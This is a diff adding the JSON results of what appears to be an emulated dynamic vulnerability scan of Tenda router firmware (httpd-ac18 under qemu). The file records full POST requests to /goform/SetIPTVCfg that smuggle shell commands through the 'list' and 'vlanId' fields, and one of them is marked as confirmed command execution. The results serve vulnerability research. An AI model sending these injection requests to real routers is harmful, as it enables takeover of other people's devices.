@@ -1,0 +1,274 @@
+{
+  "counts": {
+    "crash": 0,
+    "no-crash": 5,
+    "no-listener": 0,
+    "not-run": 0,
+    "env-broken": 0,
+    "exec-confirmed": 1
+  },
+  "verdicts": {
+    "dynamic_confirmed": 1,
+    "dynamic_crash": 0,
+    "dynamic_unverified": 0,
+    "dynamic_no_crash": 1
+  },
+  "chains": 2,
+  "positive": 1,
+  "control": {
+    "status": "no-crash",
+    "exit": null,
+    "signal": "",
+    "elapsed": 0.6,
+    "resp": "HTTP/1.0 302 Redirect\r\nServer: Http Server\r\nDate: Tue Dec 22 07:17:27 2026\r\n",
+    "resp_len": 76,
+    "runtime": "chroot+qemu-arm",
+    "stderr": ""
+  },
+  "env_broken": false,
+  "note": "no-listener 与 no-crash 分开统计；no-crash 不等于没有漏洞",
+  "schema": "mango-dynamic/1",
+  "results": [
+    {
+      "chain_index": 0,
+      "function": "formSetIptv",
+      "address": "0xb032c",
+      "endpoint": "/goform/SetIPTVCfg",
+      "source": "sub_2BA8C",
+      "source_param": "list",
+      "sink": "doSystemCmd",
+      "sink_category": "ci",
+      "via": "a1",
+      "verdict": "dynamic_confirmed",
+      "rows": [
+        {
+          "req": {
+            "function": "formSetIptv",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "list",
+            "value": "x'$(touch /tmp/tenda_dyn_proof)'",
+            "path": "/goform/SetIPTVCfg",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "51",
+              "Connection": "close"
+            },
+            "body": "list=x%27%24%28touch+%2Ftmp%2Ftenda_dyn_proof%29%27",
+            "channel": "form",
+            "desc": "list 塞 32 字节 命令注入"
+          },
+          "result": {
+            "status": "exec-confirmed",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.6,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": "",
+            "effect": ""
+          }
+        }
+      ]
+    },
+    {
+      "chain_index": 1,
+      "function": "formSetIptv",
+      "address": "0xb032c",
+      "endpoint": "/goform/SetIPTVCfg",
+      "source": "sub_2BA8C",
+      "source_param": "vlanId",
+      "sink": "doSystemCmd",
+      "sink_category": "ci",
+      "via": "a2",
+      "verdict": "dynamic_no_crash",
+      "rows": [
+        {
+          "req": {
+            "function": "formSetIptv",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "vlanId",
+            "value": "x'$(touch /tmp/tenda_dyn_proof)'",
+            "path": "/goform/SetIPTVCfg",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "53",
+              "Connection": "close"
+            },
+            "body": "vlanId=x%27%24%28touch+%2Ftmp%2Ftenda_dyn_proof%29%27",
+            "channel": "form",
+            "desc": "vlanId 塞 32 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.7,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formSetIptv",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "vlanId",
+            "value": "x'`touch /tmp/tenda_dyn_proof`'",
+            "path": "/goform/SetIPTVCfg",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "50",
+              "Connection": "close"
+            },
+            "body": "vlanId=x%27%60touch+%2Ftmp%2Ftenda_dyn_proof%60%27",
+            "channel": "form",
+            "desc": "vlanId 塞 31 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.7,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formSetIptv",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "vlanId",
+            "value": "x'\ntouch /tmp/tenda_dyn_proof\n'",
+            "path": "/goform/SetIPTVCfg",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "50",
+              "Connection": "close"
+            },
+            "body": "vlanId=x%27%0Atouch+%2Ftmp%2Ftenda_dyn_proof%0A%27",
+            "channel": "form",
+            "desc": "vlanId 塞 31 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.7,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formSetIptv",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "vlanId",
+            "value": "x'\ntouch /tmp/tenda_dyn_proof\n",
+            "path": "/goform/SetIPTVCfg",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "47",
+              "Connection": "close"
+            },
+            "body": "vlanId=x%27%0Atouch+%2Ftmp%2Ftenda_dyn_proof%0A",
+            "channel": "form",
+            "desc": "vlanId 塞 30 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.6,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        },
+        {
+          "req": {
+            "function": "formSetIptv",
+            "sink": "doSystemCmd",
+            "sink_category": "ci",
+            "param": "vlanId",
+            "value": "touch /tmp/tenda_dyn_proof",
+            "path": "/goform/SetIPTVCfg",
+            "method": "POST",
+            "host": "192.168.0.1",
+            "port": 80,
+            "headers": {
+              "Host": "192.168.0.1:80",
+              "Content-Type": "application/x-www-form-urlencoded",
+              "Content-Length": "37",
+              "Connection": "close"
+            },
+            "body": "vlanId=touch+%2Ftmp%2Ftenda_dyn_proof",
+            "channel": "form",
+            "desc": "vlanId 塞 26 字节 命令注入"
+          },
+          "result": {
+            "status": "no-crash",
+            "exit": null,
+            "signal": "",
+            "elapsed": 4.6,
+            "resp": "",
+            "resp_len": 0,
+            "runtime": "chroot+qemu-arm",
+            "stderr": ""
+          }
+        }
+      ]
+    }
+  ],
+  "skipped": [],
+  "measurements": {
+    "arch": "armel",
+    "runtime": "chroot+qemu-arm",
+    "binary": "/home/vboxuser/ac15-rootfs/bin/httpd-ac18",
+    "binary_sha256": "addecb1e2d5e7befe200b75d925c52d84f3d60db5f18c1071136648e0f70d388",
+    "port": 80,
+    "dry_run": false,
+    "max_payloads": 5,
+    "timeout": 4.0,
+    "cmd": "touch /tmp/tenda_dyn_proof",
+    "check": "/tmp/tenda_dyn_proof",
+    "one_shot": false,
+    "retry_on_error": false,
+    "rootfs": "/home/vboxuser/ac15-rootfs",
+    "host": "192.168.0.1",
+    "bootstrap_path": "/main.html"
+  },
+  "generated_at": 1797923876.6749792,
+  "binary": "/home/vboxuser/ac15-rootfs/bin/httpd-ac18"
+}
